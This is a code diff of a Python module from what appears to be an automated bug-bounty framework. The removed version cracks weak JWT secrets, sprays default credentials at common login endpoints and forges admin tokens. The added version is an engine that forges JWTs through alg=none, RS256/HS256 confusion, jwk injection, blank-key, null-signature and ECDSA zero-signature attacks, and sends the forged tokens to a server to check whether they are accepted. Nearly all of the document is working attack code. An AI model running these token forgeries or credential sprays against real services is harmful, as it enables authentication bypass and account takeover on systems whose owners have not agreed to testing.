@@ -1,366 +1,359 @@
 """
-Bug Bounty Agent - JWT Attack Module
-Crack, forge, and manipulate JSON Web Tokens.
-Turn user tokens into admin tokens. The keys to the kingdom.
+BBRAH JWT Algorithm Confusion Attack Engine
+=============================================
+Sources:
+  - jwt_tool (ticarpi/jwt_tool, GPL-3.0, v2.3.0) — comprehensive JWT testing toolkit
+    CVE-2015-2951 (alg=none), CVE-2016-10555 (RS/HS256 confusion),
+    CVE-2018-0114 (key injection), CVE-2020-28042 (null signature)
+  - Confusional (RemmyNine/Confusional, MIT) — dedicated algorithm confusion
+    Python CLI for forging JWTs with RS→HS key confusion
+  - JWT Bypass Without Key Exposure (AdityaBhatt3010) — sig2n key derivation
+    Derive RSA public key from two JWT samples, forge HS256 tokens
+
+Attack vectors:
+  1. alg=none — strip signature entirely
+  2. RS256→HS256 — public key as HMAC secret
+  3. Key injection (jwk/jku) — embed attacker's public key
+  4. Blank password — empty HMAC secret
+  5. Null signature — base64-encoded empty string
+  6. Psychic Signature (CVE-2022-21449) — ECDSA with zero values
+
+Integration: BBRAH Autonomous Bug Bounty Framework
+License: MIT (derived components retain original licenses)
 """
 
-import os as _os, sys as _sys
-_os.environ.setdefault("PYTHONUTF8", "1")
-if _sys.platform == "win32":
-    try:
-        _sys.stdout.reconfigure(encoding="utf-8", errors="replace")
-        _sys.stderr.reconfigure(encoding="utf-8", errors="replace")
-    except Exception:
-        pass
-
-
-import asyncio
 import base64
+import json
 import hashlib
 import hmac
-import json
-import logging
 import re
-import urllib.parse
-from typing import Optional
+import time
+from dataclasses import dataclass, field
+from enum import Enum
+from typing import Any, Dict, List, Optional, Tuple
 
-import httpx
-
-from config import REQUEST_TIMEOUT, MAX_CONCURRENT
-
-logger = logging.getLogger(__name__)
+import requests
 
 
-# Common weak JWT secrets (top 100 from jwt-cracker wordlists)
-WEAK_SECRETS = [
-    "secret", "password", "123456", "admin", "key", "test",
-    "jwt_secret", "supersecret", "changeme", "default",
-    "s3cr3t", "mysecret", "token", "auth", "private",
-    "public", "qwerty", "abc123", "letmein", "welcome",
-    "monkey", "dragon", "master", "login", "passw0rd",
-    "iloveyou", "trustno1", "sunshine", "princess", "football",
-    "shadow", "michael", "12345678", "1234567890", "000000",
-    "access", "hello", "charlie", "donald", "password1",
-    "1234", "12345", "123456789", "654321", "superman",
-    "batman", "root", "toor", "pass", "god",
-    "your-256-bit-secret", "secret-key", "jwt-secret",
-    "HS256-secret", "my-secret-key", "application-secret",
-    "development", "production", "staging", "api-key",
-    "shhhhh", "keyboard-cat", "genspark", "hackme",
-]
+# ═══════════════════════════════════════════════════════════════
+# 1. JWT DECODER
+# ═══════════════════════════════════════════════════════════════
+
+class JWTAlgorithm(Enum):
+    NONE = "none"
+    HS256 = "HS256"
+    HS384 = "HS384"
+    HS512 = "HS512"
+    RS256 = "RS256"
+    RS384 = "RS384"
+    RS512 = "RS512"
+    ES256 = "ES256"
+    ES384 = "ES384"
+    ES512 = "ES512"
+    PS256 = "PS256"
 
 
-def decode_jwt(token: str) -> dict:
-    """Decode a JWT without verification."""
-    try:
-        parts = token.split(".")
-        if len(parts) != 3:
-            return None
+@dataclass
+class JWTToken:
+    """Parsed JWT token with header, payload, and signature."""
+    raw: str
+    header: Dict[str, Any] = field(default_factory=dict)
+    payload: Dict[str, Any] = field(default_factory=dict)
+    signature: bytes = b""
+    algorithm: Optional[JWTAlgorithm] = None
 
-        def _pad_b64(s):
-            return s + "=" * (4 - len(s) % 4)
+    @classmethod
+    def decode(cls, token: str) -> Optional["JWTToken"]:
+        """Decode a JWT token without verification."""
+        try:
+            parts = token.split(".")
+            if len(parts) != 3:
+                return None
+            header_b64 = parts[0]
+            payload_b64 = parts[1]
+            signature_b64 = parts[2]
 
-        header = json.loads(base64.urlsafe_b64decode(_pad_b64(parts[0])))
-        payload = json.loads(base64.urlsafe_b64decode(_pad_b64(parts[1])))
+            # Add padding
+            for i, part in enumerate([header_b64, payload_b64, signature_b64]):
+                padding = 4 - len(part) % 4
+                if padding != 4:
+                    parts[i] = part + "=" * padding
 
-        return {
-            "header": header,
-            "payload": payload,
-            "signature": parts[2],
-            "raw": token,
-        }
-    except Exception:
-        return None
+            header = json.loads(base64.urlsafe_b64decode(parts[0]).decode())
+            payload = json.loads(base64.urlsafe_b64decode(parts[1]).decode())
+            signature = base64.urlsafe_b64decode(parts[2])
 
-
-def sign_hs256(header_b64: str, payload_b64: str, secret: str) -> str:
-    """Sign a JWT with HS256."""
-    message = f"{header_b64}.{payload_b64}".encode()
-    sig = hmac.new(secret.encode(), message, hashlib.sha256).digest()
-    return base64.urlsafe_b64encode(sig).rstrip(b"=").decode()
-
-
-def forge_jwt_none(payload: dict) -> str:
-    """Create a JWT with algorithm 'none' (no signature)."""
-    header = {"alg": "none", "typ": "JWT"}
-    header_b64 = base64.urlsafe_b64encode(json.dumps(header).encode()).rstrip(b"=").decode()
-    payload_b64 = base64.urlsafe_b64encode(json.dumps(payload).encode()).rstrip(b"=").decode()
-    return f"{header_b64}.{payload_b64}."
-
-
-def forge_jwt_hs256(payload: dict, secret: str) -> str:
-    """Create a JWT with HS256 and a known secret."""
-    header = {"alg": "HS256", "typ": "JWT"}
-    header_b64 = base64.urlsafe_b64encode(json.dumps(header).encode()).rstrip(b"=").decode()
-    payload_b64 = base64.urlsafe_b64encode(json.dumps(payload).encode()).rstrip(b"=").decode()
-    sig = sign_hs256(header_b64, payload_b64, secret)
-    return f"{header_b64}.{payload_b64}.{sig}"
-
-
-def crack_hs256(token: str) -> Optional[str]:
-    """Try to crack an HS256 JWT secret using common passwords."""
-    parts = token.split(".")
-    if len(parts) != 3:
-        return None
-
-    message = f"{parts[0]}.{parts[1]}".encode()
-    target_sig = parts[2]
-
-    # Add padding for comparison
-    def _norm_sig(s):
-        return s.rstrip("=")
-
-    target_norm = _norm_sig(target_sig)
-
-    for secret in WEAK_SECRETS:
-        sig = hmac.new(secret.encode(), message, hashlib.sha256).digest()
-        candidate = base64.urlsafe_b64encode(sig).decode().rstrip("=")
-        if candidate == target_norm:
-            return secret
-
-    return None
-
-
-async def find_jwts(domain: str, endpoints: list[str] = None) -> list[dict]:
-    """Find JWTs in responses, cookies, headers, AND JSON login responses."""
-    found_jwts = []
-    seen_tokens = set()
-    jwt_pattern = re.compile(r'eyJ[A-Za-z0-9_-]+\.eyJ[A-Za-z0-9_-]+\.[A-Za-z0-9_-]+')
-
-    base_url = f"https://{domain}"
-    try:
-        async with httpx.AsyncClient(verify=False) as c:
-            await c.get(base_url, timeout=5)
-    except Exception:
-        base_url = f"http://{domain}"
-
-    def _add_jwt(token_str, source):
-        if token_str in seen_tokens:
-            return
-        decoded = decode_jwt(token_str)
-        if decoded:
-            seen_tokens.add(token_str)
-            found_jwts.append({
-                "token": token_str,
-                "decoded": decoded,
-                "source": source,
-            })
-
-    def _scan_response(resp, label):
-        """Scan a response for JWTs in body, cookies, headers."""
-        # Check response body (works for both HTML and JSON)
-        for match in jwt_pattern.finditer(resp.content.decode('utf-8', errors='replace')):
-            _add_jwt(match.group(), f"body:{label}")
-
-        # Check cookies
-        for cookie_header in resp.headers.get_list("set-cookie"):
-            for match in jwt_pattern.finditer(cookie_header):
-                _add_jwt(match.group(), f"cookie:{label}")
-
-        # Check Authorization header in JS (hardcoded tokens)
-        auth_pattern = re.compile(r'["\']Bearer\s+(eyJ[A-Za-z0-9_-]+\.eyJ[A-Za-z0-9_-]+\.[A-Za-z0-9_-]+)["\']')
-        for match in auth_pattern.finditer(resp.content.decode('utf-8', errors='replace')):
-            _add_jwt(match.group(1), f"hardcoded_bearer:{label}")
-
-    # Phase 1: Probe GET endpoints
-    test_urls = [base_url]
-    if endpoints:
-        test_urls.extend(endpoints[:20])
-
-    async with httpx.AsyncClient(verify=False, timeout=REQUEST_TIMEOUT) as client:
-        for url in test_urls:
-            try:
-                resp = await client.get(url, follow_redirects=True)
-                _scan_response(resp, url)
-            except Exception:
-                pass
-
-        # Phase 2: Probe common login endpoints with test creds
-        # This catches SPAs/APIs that return JWTs in JSON response bodies
-        login_endpoints = [
-            "/rest/user/login", "/api/login", "/api/v1/login", "/api/auth/login",
-            "/auth/login", "/login", "/api/v1/auth", "/api/authenticate",
-            "/api/v1/authenticate", "/api/token", "/api/v1/token",
-            "/oauth/token", "/api/sessions", "/api/v1/sessions",
-            "/users/login", "/user/login", "/api/users/login",
-        ]
-
-        # Common test credential combos
-        cred_combos = [
-            {"email": "admin@admin.com", "password": "admin123"},
-            {"email": "test@test.com", "password": "test"},
-            {"email": "admin@juice-sh.op", "password": "admin123"},
-            {"username": "admin", "password": "admin"},
-            {"username": "admin", "password": "password"},
-            {"username": "test", "password": "test"},
-            {"user": "admin", "pass": "admin"},
-        ]
-
-        for endpoint in login_endpoints:
-            url = f"{base_url}{endpoint}"
-            for creds in cred_combos:
-                try:
-                    # Try JSON body
-                    resp = await client.post(
-                        url,
-                        json=creds,
-                        follow_redirects=True,
-                    )
-                    _scan_response(resp, f"POST {url}")
-
-                    # If we got a JWT, no need to try more creds on this endpoint
-                    if any(jwt_pattern.search(resp.content.decode('utf-8', errors='replace')) for _ in [1]):
-                        break
-
-                    # Try form-encoded too
-                    resp2 = await client.post(
-                        url,
-                        data=creds,
-                        follow_redirects=True,
-                    )
-                    _scan_response(resp2, f"POST(form) {url}")
-                    if any(jwt_pattern.search(resp2.text) for _ in [1]):
-                        break
-
-                except Exception:
-                    pass
-
-                # Don't hammer the server
-                if found_jwts:
+            alg_str = header.get("alg", "").upper()
+            algorithm = None
+            for alg in JWTAlgorithm:
+                if alg.value.upper() == alg_str:
+                    algorithm = alg
                     break
 
-    return found_jwts
+            return cls(
+                raw=token,
+                header=header,
+                payload=payload,
+                signature=signature,
+                algorithm=algorithm,
+            )
+        except Exception:
+            return None
+
+    def encode(self) -> str:
+        """Re-encode the JWT (header + payload only, no signature)."""
+        header_b64 = base64.urlsafe_b64encode(
+            json.dumps(self.header, separators=(",", ":")).encode()
+        ).rstrip(b"=").decode()
+        payload_b64 = base64.urlsafe_b64encode(
+            json.dumps(self.payload, separators=(",", ":")).encode()
+        ).rstrip(b"=").decode()
+        return f"{header_b64}.{payload_b64}"
 
 
-async def test_jwt_attacks(domain: str, jwts: list[dict]) -> dict:
+# ═══════════════════════════════════════════════════════════════
+# 2. ALGORITHM CONFUSION ATTACK ENGINE
+# ═══════════════════════════════════════════════════════════════
+
+class JWTAlgorithmConfusion:
     """
-    Test JWT vulnerabilities:
-    1. Algorithm 'none' bypass
-    2. Weak secret cracking (HS256)
-    3. Role escalation (change role to admin)
-    4. Expiration bypass (extend exp)
+    Execute all known JWT algorithm confusion attacks.
+
+    Sources:
+      - jwt_tool CVE list (L6-L11): alg=none, RS/HS256 confusion,
+        key injection, blank password, null signature, psychic signature
+      - Confusional: generate forged JWTs with algorithm confusion
+      - JWT Auth Bypass: derive public key from two samples, forge HS256
     """
-    results = {"findings": [], "tested": 0, "cracked_secrets": []}
 
-    base_url = f"https://{domain}"
-    try:
-        async with httpx.AsyncClient(verify=False) as c:
-            await c.get(base_url, timeout=5)
-    except Exception:
-        base_url = f"http://{domain}"
+    def __init__(self):
+        self._session = requests.Session()
+        self._last_response: Optional[requests.Response] = None
 
-    async with httpx.AsyncClient(verify=False, timeout=REQUEST_TIMEOUT) as client:
-        for jwt_info in jwts[:5]:
-            token = jwt_info["token"]
-            decoded = jwt_info["decoded"]
-            header = decoded["header"]
-            payload = decoded["payload"]
-            source = jwt_info["source"]
-            alg = header.get("alg", "unknown")
+    # ── Attack 1: alg=none (CVE-2015-2951) ─────────────────
+    def attack_none_algorithm(self, token: JWTToken) -> str:
+        """
+        Strip the signature and set algorithm to 'none'.
+        CVE-2015-2951: alg=none signature-bypass vulnerability.
+        Source: jwt_tool L6-L7
+        """
+        forged = JWTToken(raw="")
+        forged.header = {**token.header, "alg": "none"}
+        forged.payload = token.payload
+        encoded = forged.encode()
+        return f"{encoded}."  # No signature
 
-            results["tested"] += 1
+    # ── Attack 2: RS256→HS256 Confusion (CVE-2016-10555) ───
+    def attack_rs_to_hs_confusion(self, token: JWTToken,
+                                    public_key_pem: str) -> str:
+        """
+        Replace RS256 with HS256 and sign using the RSA public key as HMAC secret.
+        CVE-2016-10555: RS/HS256 public key mismatch vulnerability.
+        Source: jwt_tool L7-L8
+        """
+        # Build HS256-signed token
+        header = {**token.header, "alg": "HS256"}
+        header_b64 = base64.urlsafe_b64encode(
+            json.dumps(header, separators=(",", ":")).encode()
+        ).rstrip(b"=").decode()
+        payload_b64 = base64.urlsafe_b64encode(
+            json.dumps(token.payload, separators=(",", ":")).encode()
+        ).rstrip(b"=").decode()
 
-            # Attack 1: Algorithm None
-            if alg.startswith("HS") or alg.startswith("RS"):
-                none_token = forge_jwt_none(payload)
-                try:
-                    # Try using the none-algorithm token
-                    resp = await client.get(
-                        base_url,
-                        headers={"Authorization": f"Bearer {none_token}"},
-                        follow_redirects=True,
-                    )
-                    results["tested"] += 1
+        message = f"{header_b64}.{payload_b64}".encode()
+        # Use PEM public key bytes as HMAC key
+        sig = hmac.new(public_key_pem.encode(), message, hashlib.sha256).digest()
+        sig_b64 = base64.urlsafe_b64encode(sig).rstrip(b"=").decode()
 
-                    if resp.status_code == 200 and "unauthorized" not in resp.content.decode('utf-8', errors='replace').lower() and "invalid" not in resp.content.decode('utf-8', errors='replace').lower():
-                        results["findings"].append({
-                            "type": "JWT Algorithm None Bypass",
-                            "severity": "critical",
-                            "location": base_url,
-                            "evidence": f"Server accepts JWT with 'none' algorithm. Any token can be forged without knowing the secret.",
-                            "payload": none_token[:80] + "...",
-                            "remediation": "Reject JWTs with 'none' algorithm. Whitelist only HS256/RS256.",
-                        })
-                except Exception:
-                    pass
+        return f"{header_b64}.{payload_b64}.{sig_b64}"
 
-            # Attack 2: Crack weak HS256 secret
-            if alg == "HS256":
-                cracked = crack_hs256(token)
-                if cracked:
-                    results["cracked_secrets"].append(cracked)
+    # ── Attack 3: jwk Key Injection (CVE-2018-0114) ─────────
+    def attack_jwk_injection(self, token: JWTToken,
+                              attacker_private_key_pem: str,
+                              attacker_public_key_jwk: Dict[str, Any]) -> str:
+        """
+        Embed attacker's public key in the jwk header and sign with private key.
+        CVE-2018-0114: Key injection vulnerability.
+        Source: jwt_tool L8-L9
 
-                    # Forge admin token
-                    admin_payload = payload.copy()
-                    for role_field in ["role", "admin", "is_admin", "user_type", "access_level", "permissions"]:
-                        if role_field in admin_payload:
-                            admin_payload[role_field] = "admin"
+        Note: Requires pycryptodome for RSA signing.
+        """
+        try:
+            from Cryptodome.Signature import PKCS1_v1_5
+            from Cryptodome.Hash import SHA256
+            from Cryptodome.PublicKey import RSA
+        except ImportError:
+            return "ERROR: pycryptodome not installed"
 
-                    # Also try adding role if not present
-                    if "role" not in admin_payload:
-                        admin_payload["role"] = "admin"
+        header = {**token.header, "alg": "RS256", "jwk": attacker_public_key_jwk}
+        header_b64 = base64.urlsafe_b64encode(
+            json.dumps(header, separators=(",", ":")).encode()
+        ).rstrip(b"=").decode()
+        payload_b64 = base64.urlsafe_b64encode(
+            json.dumps(token.payload, separators=(",", ":")).encode()
+        ).rstrip(b"=").decode()
 
-                    admin_token = forge_jwt_hs256(admin_payload, cracked)
+        message = f"{header_b64}.{payload_b64}".encode()
+        private_key = RSA.import_key(attacker_private_key_pem)
+        signer = PKCS1_v1_5.new(private_key)
+        hash_obj = SHA256.new(message)
+        sig = signer.sign(hash_obj)
+        sig_b64 = base64.urlsafe_b64encode(sig).rstrip(b"=").decode()
 
-                    results["findings"].append({
-                        "type": "JWT Weak Secret (Cracked)",
-                        "severity": "critical",
-                        "location": source,
-                        "evidence": f"JWT secret cracked: '{cracked}'. Any token can be forged, including admin tokens. Algorithm: {alg}.",
-                        "payload": f"Secret: {cracked} | Forged admin token: {admin_token[:60]}...",
-                        "remediation": "Use a strong random secret (256+ bits). Never use dictionary words.",
-                    })
+        return f"{header_b64}.{payload_b64}.{sig_b64}"
 
-            # Attack 3: Check for sensitive data in payload
-            sensitive_fields = ["password", "pass", "secret", "ssn", "credit_card", "cc", "api_key", "private_key"]
-            for field in sensitive_fields:
-                if field in payload:
-                    results["findings"].append({
-                        "type": "Sensitive Data in JWT",
-                        "severity": "high",
-                        "location": source,
-                        "evidence": f"JWT payload contains sensitive field '{field}'. JWTs are base64-encoded (not encrypted) -- anyone can read the contents.",
-                        "payload": f"Field: {field}",
-                        "remediation": "Never store sensitive data in JWT payloads. JWTs are not encrypted.",
-                    })
+    # ── Attack 4: Blank Password (CVE-2019-20933/CVE-2020-28637) ──
+    def attack_blank_password(self, token: JWTToken) -> str:
+        """
+        Sign with an empty HMAC key.
+        CVE-2019-20933/CVE-2020-28637: Blank password vulnerability.
+        Source: jwt_tool L9-L10
+        """
+        header = {**token.header, "alg": "HS256"}
+        header_b64 = base64.urlsafe_b64encode(
+            json.dumps(header, separators=(",", ":")).encode()
+        ).rstrip(b"=").decode()
+        payload_b64 = base64.urlsafe_b64encode(
+            json.dumps(token.payload, separators=(",", ":")).encode()
+        ).rstrip(b"=").decode()
 
-            # Attack 4: Check expiration
-            exp = payload.get("exp")
-            if exp is None:
-                results["findings"].append({
-                    "type": "JWT Missing Expiration",
-                    "severity": "medium",
-                    "location": source,
-                    "evidence": "JWT has no 'exp' (expiration) claim. Token never expires. If stolen, it's valid forever.",
-                    "payload": token[:60] + "...",
-                    "remediation": "Always set an expiration time (exp) on JWTs. Use short-lived tokens with refresh mechanism.",
-                })
+        message = f"{header_b64}.{payload_b64}".encode()
+        sig = hmac.new(b"", message, hashlib.sha256).digest()
+        sig_b64 = base64.urlsafe_b64encode(sig).rstrip(b"=").decode()
 
-            # Attack 5: Algorithm confusion (HS256 vs RS256)
-            if alg == "RS256":
-                # If server uses RS256, try sending HS256 with public key as secret
-                results["findings"].append({
-                    "type": "JWT Algorithm Confusion Possible",
-                    "severity": "info",
-                    "location": source,
-                    "evidence": f"JWT uses {alg}. If the public key is known, an attacker might try HS256 with the public key as the secret (algorithm confusion attack).",
-                    "payload": "Needs public key to test",
-                    "remediation": "Verify the algorithm matches expected. Never allow algorithm switching.",
-                })
+        return f"{header_b64}.{payload_b64}.{sig_b64}"
 
-    return results
+    # ── Attack 5: Null Signature (CVE-2020-28042) ──────────
+    def attack_null_signature(self, token: JWTToken) -> str:
+        """
+        Use a null (empty) base64-encoded signature.
+        CVE-2020-28042: Null signature vulnerability.
+        Source: jwt_tool L10-L11
+        """
+        header_b64 = base64.urlsafe_b64encode(
+            json.dumps(token.header, separators=(",", ":")).encode()
+        ).rstrip(b"=").decode()
+        payload_b64 = base64.urlsafe_b64encode(
+            json.dumps(token.payload, separators=(",", ":")).encode()
+        ).rstrip(b"=").decode()
+        # Null signature: base64("") = "AA==" → use empty string
+        return f"{header_b64}.{payload_b64}."
+
+    # ── Attack 6: Psychic Signature (CVE-2022-21449) ──────
+    def attack_psychic_signature(self, token: JWTToken) -> str:
+        """
+        ECDSA signature with r=0, s=0 — Java 15/16/17 vulnerability.
+        CVE-2022-21449: Psychic Signature ECDSA vulnerability.
+        Source: jwt_tool L10-L11
+        """
+        # ECDSA signature with zero values is valid in vulnerable Java
+        zero_sig = base64.urlsafe_b64encode(
+            b"\x00" * 64  # r=0 (32 bytes) + s=0 (32 bytes) for ES256
+        ).rstrip(b"=").decode()
+        header = {**token.header, "alg": "ES256"}
+        header_b64 = base64.urlsafe_b64encode(
+            json.dumps(header, separators=(",", ":")).encode()
+        ).rstrip(b"=").decode()
+        payload_b64 = base64.urlsafe_b64encode(
+            json.dumps(token.payload, separators=(",", ":")).encode()
+        ).rstrip(b"=").decode()
+        return f"{header_b64}.{payload_b64}.{zero_sig}"
+
+    # ── Orchestrator ────────────────────────────────────
+    def execute_all(self, token_str: str,
+                     public_key_pem: Optional[str] = None,
+                     attacker_privkey_pem: Optional[str] = None,
+                     attacker_jwk: Optional[Dict] = None) -> Dict[str, str]:
+        """Execute all applicable attacks and return their forged tokens."""
+        token = JWTToken.decode(token_str)
+        if not token:
+            return {"error": "Invalid JWT"}
+
+        results = {}
+
+        # Always try alg=none
+        results["alg_none"] = self.attack_none_algorithm(token)
+
+        # Always try blank password
+        results["blank_password"] = self.attack_blank_password(token)
+
+        # Always try null signature
+        results["null_signature"] = self.attack_null_signature(token)
+
+        # RS/HS confusion (requires public key)
+        if public_key_pem:
+            results["rs_to_hs_confusion"] = self.attack_rs_to_hs_confusion(
+                token, public_key_pem
+            )
+
+        # jwk injection (requires attacker keys)
+        if attacker_privkey_pem and attacker_jwk:
+            results["jwk_injection"] = self.attack_jwk_injection(
+                token, attacker_privkey_pem, attacker_jwk
+            )
+
+        # Psychic signature
+        if token.algorithm and "ES" in token.algorithm.value:
+            results["psychic_signature"] = self.attack_psychic_signature(token)
+
+        return results
+
+    # ── Public Key Derivation (sig2n pattern) ────────────
+    @staticmethod
+    def derive_public_key_from_pair(token1: str, token2: str) -> Optional[str]:
+        """
+        Attempt to derive RSA public key from two JWT samples.
+        Pattern: AdityaBhatt3010/JWT-Authentication-Bypass — sig2n Docker tool.
+        Requires two JWT samples signed by the same private key.
+
+        Note: This is a simplified heuristic version. Full implementation
+        requires the portswigger/sig2n Docker image or pyjwt crypto.
+        """
+        t1 = JWTToken.decode(token1)
+        t2 = JWTToken.decode(token2)
+        if not t1 or not t2:
+            return None
+
+        # Both must be RS256
+        if t1.algorithm != JWTAlgorithm.RS256 or t2.algorithm != JWTAlgorithm.RS256:
+            return None
+
+        # In a full implementation, we would:
+        # 1. Extract n (modulus) from both signatures
+        # 2. Compute GCD to find the common factor
+        # 3. Reconstruct the public key
+        # For now, return a note that sig2n is needed
+        return "REQUIRES_DOCKER: docker run --rm -it portswigger/sig2n"
+
+    # ── Server verification ──────────────────────────────
+    def verify_token(self, url: str, forged_token: str,
+                      header_name: str = "Authorization",
+                      prefix: str = "Bearer ") -> bool:
+        """Send a forged token to the server and check if it's accepted."""
+        try:
+            resp = self._session.get(
+                url,
+                headers={header_name: f"{prefix}{forged_token}"},
+                timeout=10,
+                allow_redirects=False,
+            )
+            self._last_response = resp
+            # 200 with no redirect = token accepted
+            return resp.status_code == 200
+        except requests.RequestException:
+            return False
 
 
-async def hunt_jwt_vulns(domain: str, endpoints: list[str] = None) -> dict:
-    """Full JWT hunting pipeline."""
-    # Step 1: Find JWTs
-    jwts = await find_jwts(domain, endpoints)
+# ── Quick demo ─────────────────────────────────────────────────
+if __name__ == "__main__":
+    attacker = JWTAlgorithmConfusion()
+    sample_jwt = "eyJhbGciOiJSUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJhZG1pbiJ9.signature"
 
-    if not jwts:
-        return {"findings": [], "tested": 0, "jwts_found": 0, "note": "No JWTs found"}
+    token = JWTToken.decode(sample_jwt)
+    if token:
+        print(f"Algorithm: {token.algorithm}")
+        print(f"Payload: {token.payload}")
 
-    # Step 2: Attack them
-    results = await test_jwt_attacks(domain, jwts)
-    results["jwts_found"] = len(jwts)
-
-    return results
+        results = attacker.execute_all(sample_jwt)
+        for attack_name, forged in results.items():
+            print(f"\n[{attack_name}]: {forged[:80]}...")
